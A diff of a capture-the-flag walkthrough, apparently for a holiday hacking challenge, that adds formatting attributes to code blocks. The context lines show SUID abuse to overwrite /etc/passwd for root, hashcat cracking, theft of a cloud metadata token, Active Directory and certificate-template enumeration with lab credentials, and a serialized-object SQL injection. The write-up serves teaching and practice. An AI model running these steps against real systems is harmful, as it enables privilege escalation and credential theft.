@@ -259,6 +259,7 @@ Data parameter: input-1=0&input-2=0&input-3=1&input-4=0&input-5=0&input-6=1&inpu
 Server response:
 {'hash': '5585058f49a89fcbfe8e4bf5082c5a2161e9e4535f954ba4893b9cafdd0d2196', 'resourceId': 'c765e568-aaa2-4a9d-ae92-b02f565c42fc'}
 ```
+{: data-commands="1" }
 
 Go back into the web browser, and mark findings 3, 6, and 9 as hallucinations.
 
@@ -346,6 +347,7 @@ elf@c74dc64dd0f7:~$ /usr/bin/simplecopy
 Usage: /usr/bin/simplecopy <source> <destination>
 elf@c74dc64dd0f7:~$ /usr/bin/simplecopy /etc/passwd /tmp/passwd
 ```
+{: data-label="Terminal transcript" }
 
 <ol><li>Search the system for binaries that have SUID bit set.</li><li>Run the <code>simplecopy</code> binary to identify its use.</li><li>Copy <code>/etc/passwd</code></li></ol>
 
@@ -357,6 +359,7 @@ On a separate system which has `openssl` installed, generate an MD5 Hash, with a
 ralexander@baseimage:~$ openssl passwd -1 -salt hack zentester
 $1$hack$odcXTFEQQZKvzAQ65tN0L.
 ```
+{: data-commands="1" }
 
 Copy the value of the hash, and go back to the HHC terminal. Use `sed` to add the password hash to the `root` user. Save the output as a separate file, as we cannot edit the `/tmp/passwd`. Copy the file to `/etc/passwd`, and elevate permissions, entering a password of `zentester` when prompted.
 
@@ -368,6 +371,7 @@ Password:
 root@c74dc64dd0f7:/home/elf# id
 uid=0(root) gid=0(root) groups=0(root)
 ```
+{: data-label="Terminal transcript" }
 
 #### Enumerate as `root` {#enumerate-as-root}
 
@@ -493,6 +497,7 @@ Email
 | where link == "http://madelvesnorthpole.org/published/search/MonthlyInvoiceForReindeerFood.docx"
 | project recipient, sender, subject
 ```
+{: data-label="KQL" }
 
 #### Case 2 - Someone Got Phished {#case-2someone-got-phished}
 
@@ -524,6 +529,7 @@ FileCreationEvents
 | where hostname == 'Y1US-DESKTOP' and timestamp between (datetime(2023-12-02T10:12:42) .. datetime(2023-12-02T10:20:00Z))
 | distinct timestamp, filename
 ```
+{: data-label="KQL" }
 
 #### Case 4 - Compromised Host... Time for a Deep Dive {#case-4compromised-host-time-for-a-deep-dive}
 
@@ -539,6 +545,7 @@ ProcessEvents
 and ( process_commandline contains "net use" or process_commandline contains "ligolo" or process_commandline == "net share")
 | project timestamp, parent_process_name, process_commandline, process_name, hostname, username
 ```
+{: data-label="KQL" }
 
 #### Case 5 - A Hidden Message {#case-5a-hidden-message}
 
@@ -552,6 +559,7 @@ ProcessEvents
 and process_commandline contains "powershell"
 | project timestamp, parent_process_name, process_commandline, process_name, hostname, username
 ```
+{: data-label="KQL" }
 
 The answers to questions 1 and 2 come from the first powershell command run. The answer to number 2 has to be decoded, and then reversed.  The answer to question #3 comes from decoding the value to the second powershell command, and converting the numbers in the `ChaR[]]...` through `101))` string from decimal to ASCII - using Bard, or ChatGPT.
 
@@ -567,6 +575,7 @@ ProcessEvents
 and process_commandline contains "powershell"
 | project timestamp, parent_process_name, process_commandline, process_name, hostname, username
 ```
+{: data-label="KQL" }
 
 Decode the base64 encoded string on your local system to get the answers to the two questions.
 
@@ -635,6 +644,7 @@ In hashcat's [example hashes](https://hashcat.net/wiki/doku.php?id=example_hashe
 ```text
 hashcat -a 0 -m 18200 hash.txt password_list.txt -w 1 -u 1 --kernel-accel 1 --kernel-loops 1 --force
 ```
+{: data-label="Shell" }
 
 #### Password Cracked! {#password-cracked}
 
@@ -720,6 +730,7 @@ SHA256:qBeJ23dgnmvdsG20iMa3O28Ra+fl2mmFDxiyy5q9YsI zentesty SSHenanigans
 The key's randomart image is:
 < -- Redacted -- > 
 ```
+{: data-commands="1" }
 
 Copy the public key, and paste it into the https://northpole-ssh-certs-fa.azurewebsites.net/api/create-cert?code=candy-cane-twirl site.
 
@@ -731,6 +742,7 @@ Take the output of `ssh_cert` from the website, and replace the content of the p
 ❯ ssh monitor@ssh-server-vm.santaworkshopgeeseislands.org -i zentester
 monitor@ssh-server-vm:~$
 ```
+{: data-commands="1" }
 
 On the VM, curl for the IAM service and extract the access token:
 
@@ -933,6 +945,7 @@ Request a token for `https://vault.azure.net` (note that there is no forward sla
 ```text
 alabaster@ssh-server-vm:~$ vaulttoken=$(curl 'http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https%3A%2F%2Fvault.azure.net' -H Metadata:true -s | jq -r .access_token)
 ```
+{: data-commands="1" }
 
 Use the token to get the secret for the `tmpAddUserScript`:
 
@@ -947,6 +960,7 @@ Run `ldapdomaindump` to enumerate more about the AD environment, using the usern
 ```text
 (.venv) alabaster@0200868bb3dc:~/.venv/bin$ ldapdomaindump -u Northpole.local\\elfy -p 'J4`ufC49/J4766' 10.0.0.53
 ```
+{: data-commands="1" }
 
 An important note is that by reading the `domain_users.grep`, we find out that Alabaster is a domain admin. Set the password as an environment variable, and then run `certipy` to find any vulnerable CA templates.
 
@@ -954,6 +968,7 @@ An important note is that by reading the `domain_users.grep`, we find out that A
 password="J4\`ufC49/J4766"
 (.venv) alabaster@effd915066bd:~/.venv/bin$ certipy find -vulnerable -target 10.0.0.53 -u elfy@northpole.local -p $password
 ```
+{: data-label="Terminal transcript" }
 
 There is one vulnerable template:
 
@@ -1000,6 +1015,7 @@ The text from the `InstructionsForEnteringSatelliteGroundStation.txt` is needed 
 ```text
 And he whispered, 'Now I shall be out of sight; So through the valley and over the height.' And he'll silently take his way.
 ```
+{: data-label="Excerpt" }
 
 Paste that into the text box, and click **Generate Speech**. It will create an mp3 file which you download.  Then navigate to the door located through the forest in Spaceport Point on Space Island. Click on the graphic, and you will be prompted to upload the mp3 you just created.  It will load, and play.
 
@@ -1086,6 +1102,7 @@ The output from the Debug service prints within the same text box on the `Apps L
 ```text
 ; INSERT INTO satellite_query (object) VALUES (UNHEX('aced00057372001f536174656c6c697465517565727946696c65466f6c6465725574696c69747912d4f68d0eb392cb0200035a0007697351756572795a000869735570646174654c000f706174684f7253746174656d656e747400124c6a6176612f6c616e672f537472696e673b7870010174003955504441544520706f696e74696e675f6d6f646520534554206e756d65726963616c5f6d6f646520203d2031205748455245206964203d20313b'));
 ```
+{: data-label="Query fragment" }
 
 After inserting, check the **Published Parameter Values** tab, and if the Parameter has been enabled (via the **Parameter Service** tab) - the `PointingMode` value will change to `Sun Pointing Mode`!
 
